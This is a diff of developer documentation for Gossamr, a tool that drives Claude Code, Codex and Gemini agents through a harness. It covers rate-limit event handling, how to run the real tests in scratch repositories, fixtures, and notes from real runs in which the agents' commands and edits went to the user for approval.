+- Every normal-profile `init` recorded in `print` mode with 2.1.330 (`spikes/acp/fixtures/claude/native/`) lists `CronCreate`, `CronDelete`, `CronList`, `ScheduleWakeup`, `Monitor` and, on most logins, `RemoteTrigger` among its tools. An agent can call them in `-p`, and a job or wake-up they set belongs to the process, so the close drops it. In 2.1.332 (from review, not a recording) the `Monitor` tool registers a `local_bash` task with kind `monitor` and `is_backgrounded: true`, which keeps the session from resting while it runs; `monitor_mcp` is an MCP server's monitor. A cron job or wake-up is no task in the stream, so nothing holds the session open for it.
+- Whether `/loop` is offered could not be read: the redactor trims the recorded `slash_commands` to the plugin's own and one count, and no recording sends it.
+- A locked session (Pip) lists none of these.
+- How 2.1.332 says a foreground command moved to the background (at its timeout, or to let a queued message through) comes from review, not a recording: only `task_updated` with `patch.is_backgrounded: true`. The driver counts such a task as background work from then on. Claude's own housekeeping tasks (`post_turn_memory`, `dream`, `auto_mode_scan`, and any task started with `ambient: true`, such as a `skip_transcript` fork worker or a watcher Claude starts by itself) and any task started with `is_backgrounded: false` are not counted.
+
+Not checked: whether a job set with `CronCreate` or `ScheduleWakeup` in `-p` fires at all while the session sits idle with stdin open, and so whether the close loses anything an agent of a run would set.
+
+## A usage limit (Claude Code 2.1.332, read from the CLI's own schema, not a recorded run)
+
+This comes from the installed CLI's message schema, read statically. No real run hit a limit for it, and no stream of one is recorded.
+
+Claude says a `rate_limit_event` line with `rate_limit_info`: `{status: "allowed" | "allowed_warning" | "rejected", resetsAt?: int, rateLimitType?: "five_hour" | "seven_day" | "seven_day_opus" | "seven_day_sonnet" | "seven_day_overage_included" | "overage", utilization?, overageStatus?, overageResetsAt?, …}`. `resetsAt` is `Math.round(Number(anthropic-ratelimit-unified-reset))`, the API's reset header, in seconds since the Unix epoch.
+
+The CLI emits `rate_limit_event` only when the info changes, not once per turn. A prompt sent while a limit still holds is refused with no new event. When Claude goes on with another model it says `{type: "system", subtype: "model_fallback", …}`.
+
+What the harness does with it (`crates/harness/src/claude/driver.rs`):
+
+- A `rejected` event marks the session as limited, with its reset, unless `overageStatus` is `allowed` or `allowed_warning` (extra usage carries the turn on). Any other status clears the mark, and so do `model_fallback`, a turn that succeeds and a failure of the session. The mark outlasts a turn that fails and a new prompt, because the CLI does not repeat the event.
+- A turn is a usage limit (`usage_limit`, with `resets_at`) only if its `result` is an error while marked.
+- With no event, a failed turn's text names one: "usage limit", "hit your limit", "hour limit reached", "weekly limit reached" or "out of extra usage". The older wording `Claude AI usage limit reached|<epoch>` carries its reset after the bar.
+- A `resetsAt` not after the epoch, or more than about a year ahead, is taken as unknown, in the harness and again in Gossamr (`src-tauri/src/runs/consumer.rs`).
+
+Not checked: the exact text of a real limited turn's `result`, and whether a `rejected` event always comes before it.
+
 ## Running the real tests
 
+They use your own logins and spend a little of each, so run them one at a time, by name. The ones in the app start the debug harness, so build it first.
+
 ```
-GOSSAMR_SCRATCH=<folder> cargo test real_ -- --ignored --test-threads=1
-env -i HOME=$HOME PATH=/usr/bin:/bin GOSSAMR_SCRATCH=<folder> <test binary> real_daemon --ignored --nocapture
+cargo build -p harness
+cargo test -p gossamr -- --ignored claude_on_harness_real --nocapture
+cargo test -p harness -- --ignored claude_real
 ```
 
-Each test creates its own config directory and repository under `GOSSAMR_SCRATCH` (default: the system temp folder), trusts the repository in that scratch config only, and on exit stops and removes what it started, waits for the scratch daemon to exit, and deletes the folder. They never read or write the real `~/.claude`.
+- In the app (`src-tauri/src/runs/harness_real_tests.rs`): `claude_on_harness_real`, `auto_mode_real`, `pip_real`, `codex_on_harness_real`, `gemini_on_harness_real`.
+- In the harness (`crates/harness/tests/`): `claude_real`, `codex_real`, `codex_approvals_real`, `gemini_real`.
+
+Each works in a scratch repository whose remote is a local bare repository. It only reads the login and compares it before and after. The app's tests keep the app's data, its vault and the clones in temp folders, never `~/Gossamr`.
 
 ## Fixtures
 
-`src-tauri/test-fixtures/agents/` holds hand-sanitised files that follow the field structure above, with neutral names and paths: `agents-2.1.286.json` (working, blocked with a question, permission-waiting, done, stopped, an old blocked session, two interactive), `agents-unknown.json` (unknown state, unknown fields, mistyped fields, non-objects), `state-question.json`, `state-permission.json`, `state-done.json`, `state-old-2.1.236.json`, `timeline.jsonl`. They were written from the shapes recorded in the plan and checked against the scratch run's output, not copied from the person's own sessions, which were not read. `intent` and `providerEnv` appear in them with marker text so tests prove they are never read.
+`src-tauri/test-fixtures/agents/` holds hand-sanitised files that follow the field structure above, with neutral names and paths: `agents-2.1.286.json` (working, blocked with a question, permission-waiting, done, stopped, an old blocked session, two interactive), `agents-unknown.json` (unknown state, unknown fields, mistyped fields, non-objects), `state-question.json`, `state-permission.json`, `state-done.json`, `state-old-2.1.236.json`, `timeline.jsonl`. Only the two `agents-*.json` files are still read by a test. They were written from the shapes recorded in the plan and checked against the scratch run's output, not copied from the person's own sessions, which were not read. `intent` and `providerEnv` appear in them with marker text so tests prove they are never read.
 
 ## Fake `claude`
 
-`src-tauri/test-support/fake-claude.sh` is driven by `FAKE_CLAUDE_SCENARIO` (a `key=value` file; its keys are listed at the top of the script). It keeps sessions and `jobs/<id>/` files next to the scenario, records every call's cwd and arguments in `calls.log` and the names of its environment variables in `env.last`.
+`crates/harness/test-support/fake-claude.sh` (`harness::testing::FAKE_CLAUDE`) stands in for the sign-in check and the old background commands; the harness's drivers are tested with `wire-replay` and `fake-codex-app-server`. It is driven by `FAKE_CLAUDE_SCENARIO` (a `key=value` file; its keys are listed at the top of the script). It keeps sessions and `jobs/<id>/` files next to the scenario, records every call's cwd and arguments in `calls.log` and the names of its environment variables in `env.last`.
 
-## Session names
+## Historical: session names
 
-Gossamr titles every session it starts `Gossamr: <ticket key> <kind>` (for example `Gossamr: CE-773 investigate`) so it is recognisable in `claude agents`, `claude attach` and the desktop sessions. `--name` carries the title; `--worktree`, the folder and the `worktree-<slug>` branch keep the plain slug, and the run spec and its digest are untouched (the prefix is added where the launch request is built). Verified on 2.1.286 by `real_prefixed_session_name_is_listed_unchanged_and_the_worktree_keeps_the_slug` (ignored, scratch config): a colon and a space in `--name` arrive as one argument, the `backgrounded \u00b7 <id> \u00b7 <name>` line prints the name whole, `claude agents --json` returns it unchanged, and the worktree and branch use the slug. Nothing reads a session's name to find a run: runs are matched by worktree path or short id, `--resume` keeps the saved name, and the `name` fields of the listing and of the launch output are not used outside tests. Sessions started before this keep their old titles.
+A harness session has no title from Gossamr; only `move_to_harness` still looks for this one. Gossamr titled every `--bg` session it started `Gossamr: <ticket key> <kind>` (for example `Gossamr: CE-773 investigate`) so it is recognisable in `claude agents`, `claude attach` and the desktop sessions. `--name` carries the title; `--worktree`, the folder and the `worktree-<slug>` branch keep the plain slug, and the run spec and its digest are untouched (the prefix is added where the launch request is built). Verified on 2.1.286 by `real_prefixed_session_name_is_listed_unchanged_and_the_worktree_keeps_the_slug` (ignored, scratch config): a colon and a space in `--name` arrive as one argument, the `backgrounded \u00b7 <id> \u00b7 <name>` line prints the name whole, `claude agents --json` returns it unchanged, and the worktree and branch use the slug. Nothing reads a session's name to find a run: runs are matched by worktree path or short id, `--resume` keeps the saved name, and the `name` fields of the listing and of the launch output are not used outside tests. Sessions started before this keep their old titles.
 
 ## Codex smoke test (step c0 of docs/connections-proposal.md)
 
@@ -412,7 +505,9 @@ Seen on 2 Nov 2026 with codex-cli 0.165.0-alpha.1.2. Gossamr's code relies on ea
 - **If it fails.** A non-zero exit, output that is not this shape, more than 8 MB, or no answer in 20 seconds gives the built-in list. A failed ask is tried again after a minute and a good one after ten.
 - **Not used here.** `codex delete --force <uuid>` and the MCP approval key `default_tools_approval_mode="approve"` (C2) matter from c4 on, when Gossamr starts and removes Codex sessions.
 
-## Codex runner (steps X04 to X08 of docs/plan-codex-runner.md)
+## Historical: Codex runner (steps X04 to X08 of docs/plan-codex-runner.md)
+
+Codex runs go through the harness now (see "Codex runs on the harness"). `runs/codex/`, its run folder and the tests named here are gone.
 
 Read from the code on `main` after X05 and from the 0.166 binary's help and strings (codex-cli 0.166.0-alpha.5.1, 3 Nov 2026). Nothing in this section was run against a real login; the owner check at the end does that.
 
@@ -484,3 +579,23 @@ Not run yet. Use a scratch `CODEX_HOME`, a throwaway repo and a small model. Rec
 - [ ] Stop a run with SIGINT and check no child process is left.
 - [ ] Clean up the run. The worktree, branch, run folder and thread (`codex delete --force <uuid>`) are gone.
 - [ ] Check the ChatGPT.app copy and, if installed, an npm copy: does SIGINT to the pid end the real process?
+
+## Codex runs on the harness (H12, codex-cli 0.171.0, 29 Nov 2026)
+
+From `cargo test -p gossamr -- --ignored codex_on_harness_real`, on the owner's own `~/.codex` login with its own settings, in a scratch clone whose remote is a local bare repository. The run went `launching -> working -> needsPermission -> working -> needsAnswer -> working -> needsPermission -> working -> needsPermission -> working -> done`.
+
+- Under this login's settings every write outside a plain read came to Needs you: `git fetch origin main` and `git add NOTES.md && git commit -m ...` each as an `item/commandExecution/requestApproval`, and the edit of NOTES.md through `apply_patch` as an `item/fileChange/requestApproval`. A command comes as `/bin/zsh -lc '<line>'`, with `commandActions` holding the line alone.
+- A command's request lists `availableDecisions`: `accept`, `acceptWithExecpolicyAmendment` (with the amendment Codex proposes, which would allow the same command from then on) and `cancel`. Gossamr answers only `accept` or `decline`.
+- The worktree edit's request had `grantRoot: null` and its item's `changes` (path, `kind` and a unified `diff`), so it could be allowed. No request in this run asked for a root, so what `accept` does with a `grantRoot` is still not shown, and such a request stays deny-only.
+- Asked to edit with "your patch tool (apply_patch), not a shell command", Codex did. Without that it wrote the file with `printf ... > NOTES.md` under an escalation, which a reader cannot check as an edit of one file.
+- `~/.codex` held the same files before and after, apart from Codex's own run records (its `logs_`, `state_` and `thread_history_` databases, `models_cache.json`, `shell_snapshots/`, `thread-writer-locks/` and their write-ahead files). No `config.toml` was written.
+
+## Gemini runs on the harness (H13, agy 1.5.14, 29 Nov 2026)
+
+From `cargo test -p gossamr -- --ignored gemini_on_harness_real`, on the owner's own agy login (its usual setup, `~/.gemini`), in a scratch clone whose remote is a local bare repository. The passing run went `launching -> working -> needsPermission -> working -> needsAnswer -> working -> needsPermission -> working -> needsPermission -> working -> needsPermission -> working -> done`.
+
+- In agy's default mode every command and edit came to Needs you as `session/request_permission`: `run_command` with `CommandLine` (a `git fetch origin main && git status && ...` check, the commit, then a `git status && git show HEAD`), and `edit_file` with `Path`, `Target` and `Replacement`. agy chose a different read-only git check each run (`git log --oneline -n 3 HEAD origin/main`, `git rev-list --left-right --count HEAD...origin/main`, `git rev-list --count HEAD..origin/main`), so the test allows by kind: an edit inside the worktree, and git on the worktree's own repository with no other repository, config or path outside it, and no push. Each was answered `allow_once`. The calls to Gossamr's own tools (`mcp_<name>_ask`, `mcp_<name>_result`) were allowed by the driver, by exact name, and never reached Needs you.
+- Told that its answer comes as the next message, agy asked through `ask`, wrote that it was waiting, and ended its turn once the call returned "question pending" (about 180 s after it asked: the harness holds the call up to agy's cut). The answer then went in as the next prompt, and agy carried on from it.
+- agy writes a folder per session in `~/.gemini/antigravity-cli/mcp/<endpoint name>/`, one file per tool of the endpoint (`ask.json`, `read_ticket.json`, `read_workstream.json`, `result.json`, a few hundred bytes each). Their contents were not read, so **it is not yet known whether they hold the session's token** as well as its tool list. The endpoint's name is new each session, so the folders pile up, one per session; agy does not remove them, and Gossamr leaves the login's folder alone.
+- Otherwise `~/.gemini` changed only in agy's own session records: `conversations/`, `brain/`, `annotations/`, `implicit/`, `conversation_summaries.db`, `jetbox_summaries_proto.pb`, `log/` and the times of `bin/agentapi`, `cache/onboarding.json` and the empty `crashes/`. No settings or credential file changed. The snapshot is of names, sizes and times only.
+- agy has no status command (H0), so Settings reads an installed agy as ready and names no account; a signed-out agy answers `session/new` "Authentication required", which the driver reports as signed out. agy has no command to resume a session in Terminal, so a Gemini run is never handed over.
